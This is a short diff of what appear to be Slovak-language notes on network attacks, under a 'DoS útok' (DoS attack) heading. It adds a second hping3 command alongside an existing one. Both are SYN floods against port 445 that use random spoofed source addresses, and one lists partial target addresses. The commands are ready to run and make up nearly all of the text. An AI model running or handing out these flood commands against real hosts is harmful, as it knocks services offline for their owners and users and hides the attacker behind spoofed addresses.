@@ -75,8 +75,16 @@ Získanie sekvenčných čísel:
 DoS útok
 
 
+1:
+
+
 `hping3 -V -c 1000000 -d 120 -S -w 64 -p 445 -s 445 --flood --rand-source IP`
 
+
+2:
+
+
+`hping3 -S -P -U -V --rand-source --flood -p 445 IP (35.78 || 35.29)`
 
 
 Bind ctrl+z
